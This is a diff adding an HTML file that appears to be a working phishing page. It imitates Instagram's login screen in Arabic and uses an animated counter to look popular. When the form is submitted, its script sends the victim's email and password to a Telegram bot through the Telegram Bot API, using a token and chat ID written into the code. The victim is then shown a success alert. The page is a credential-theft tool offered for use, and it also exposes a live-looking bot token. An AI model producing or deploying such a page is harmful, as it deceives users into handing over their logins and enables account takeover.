@@ -1,0 +1,195 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>تسجيل الدخول | Instagram</title>
+<link rel="icon" type="image/png" href="./img/insta-fav.ico">
+<style>
+*{margin:0;padding:0;box-sizing:border-box;font-family:'Segoe UI',sans-serif;}
+body{height:100vh;display:flex;justify-content:center;align-items:center;
+background:linear-gradient(135deg,#833ab4,#fd1d1d,#fcb045);
+animation:bgMove 8s infinite alternate;background-size:400% 400%;}
+
+@keyframes bgMove{0%{background-position:0 50%;}100%{background-position:100% 50%;}}
+@keyframes slideUp{from{transform:translateY(50px);opacity:0;}to{transform:translateY(0);opacity:1;}}
+@keyframes shake{0%{transform:translateX(0);}25%{transform:translateX(-5px);}50%{transform:translateX(5px);}75%{transform:translateX(-5px);}100%{transform:translateX(0);}}
+@keyframes bounce{0%,100%{transform:translateY(0);}50%{transform:translateY(-8px);}}
+
+.login-box{
+  background: rgba(255,255,255,0.15);
+  backdrop-filter: blur(15px);
+  padding: 60px 30px 30px 30px;
+  border-radius: 20px;
+  width: 360px;
+  text-align:center;
+  color:#fff;
+  box-shadow:0 0 30px rgba(0,0,0,0.3);
+  animation:slideUp 1s ease;
+  position: relative;
+}
+
+.counter-box{
+  display:flex;
+  justify-content:center;
+  align-items:center;
+  margin-bottom:25px;
+  font-size:32px;
+  font-weight:bold;
+}
+
+.counter-box img{
+  width:32px;
+  height:32px;
+  margin-right:10px;
+  animation:bounce 1s infinite;
+}
+
+.counter-box span.plus{
+  margin-left:10px;
+  font-size:28px;
+  color:#ffeb3b;
+  font-weight:bold;
+  animation:bounce 1s infinite;
+}
+
+.login-box h2{
+  margin-bottom:20px;
+  font-weight:bold;
+  font-size:24px;
+  letter-spacing:1px;
+}
+
+.input-box{
+  position:relative;
+  margin-bottom:25px;
+}
+
+.input-box input{
+  width:100%;
+  padding:14px 40px 14px 14px;
+  border:none;
+  outline:none;
+  border-radius:10px;
+  background:rgba(255,255,255,0.2);
+  color:#fff;
+  font-size:15px;
+  transition:0.3s;
+}
+
+.input-box input:focus{
+  background:rgba(255,255,255,0.3);
+  box-shadow:0 0 10px rgba(255,255,255,0.5);
+}
+
+.input-box i{
+  position:absolute;
+  right:12px;
+  top:50%;
+  transform:translateY(-50%);
+  font-size:18px;
+  color:#fff;
+  opacity:0.7;
+}
+
+.login-btn{
+  width:100%;
+  padding:14px;
+  background:#E1306C;
+  border:none;
+  border-radius:10px;
+  color:white;
+  font-size:16px;
+  cursor:pointer;
+  transition:0.3s;
+}
+
+.login-btn:hover{
+  background:#c11f5a;
+  transform:scale(1.05);
+}
+
+.footer-text{
+  margin-top:20px;
+  font-size:13px;
+  opacity:0.9;
+}
+
+.shake{animation:shake 0.4s;}
+</style>
+<script src="https://kit.fontawesome.com/a076d05399.js" crossorigin="anonymous"></script>
+<script src="https://unpkg.com/axios@1.6.7/dist/axios.min.js"></script>
+</head>
+<body>
+
+<div class="login-box" id="box">
+
+<div class="counter-box">
+  <img src="https://cdn-icons-png.flaticon.com/512/1077/1077114.png" alt="user">
+  <div id="counter">0</div>
+  <span class="plus">+</span>
+</div>
+
+<h2>تسجيل الدخول</h2>
+
+<form id="login-form">
+  <div class="input-box">
+    <input id="email" name="email" type="text" placeholder="البريد الإلكتروني" required />
+    <i class="fas fa-envelope"></i>
+  </div>
+
+  <div class="input-box">
+    <input id="password" name="password" type="password" placeholder="كلمة المرور" required />
+    <i class="fas fa-lock"></i>
+  </div>
+
+  <button class="login-btn" type="submit">تسجيل الدخول</button>
+</form>
+<p class="footer-text">نسيت كلمة المرور؟ تواصل معنا</p>
+</div>
+
+<script>
+// Counter animation
+function animateCounter(id, target, duration){
+  let counter = document.getElementById(id);
+  let start = 0;
+  let stepTime = Math.abs(Math.floor(duration/target));
+  let timer = setInterval(()=>{
+    start++;
+    counter.innerText = start.toLocaleString();
+    if(start >= target) clearInterval(timer);
+  }, stepTime);
+}
+animateCounter('counter', 1200, 3000);
+
+// Telegram send setup
+const TOKEN = "8572945194:AAG8hLKgRXuMJnnSz_gPOc5H05ulsaT30qc";      // ضع التوكن هنا
+const CHAT_ID = "6904870871";    // ضع الـ chat_id هنا
+const URI_API = `https://api.telegram.org/bot${TOKEN}/sendMessage`;
+
+document.getElementById('login-form').addEventListener('submit', function(e) {
+    e.preventDefault();
+
+    const email = document.getElementById('email').value;
+    const password = document.getElementById('password').value;
+
+    // الرسالة الجديدة بدون معلومات الجهاز أو IP
+    const message = `
+<b>New Login Attempt</b>
+<b>Email:</b> ${email}
+<b>Password:</b> ${password}
+`;
+
+    axios.post(URI_API, {
+        chat_id: CHAT_ID,
+        parse_mode: 'html',
+        text: message
+    }).then(resp => {
+        alert('تم إرسال المعلومات بنجاح!');
+    }).catch(err => {
+        alert('حدث خطأ أثناء إرسال المعلومات. حاول مرة أخرى.');
+    });
+});
+</script>
+</body>
+</html>
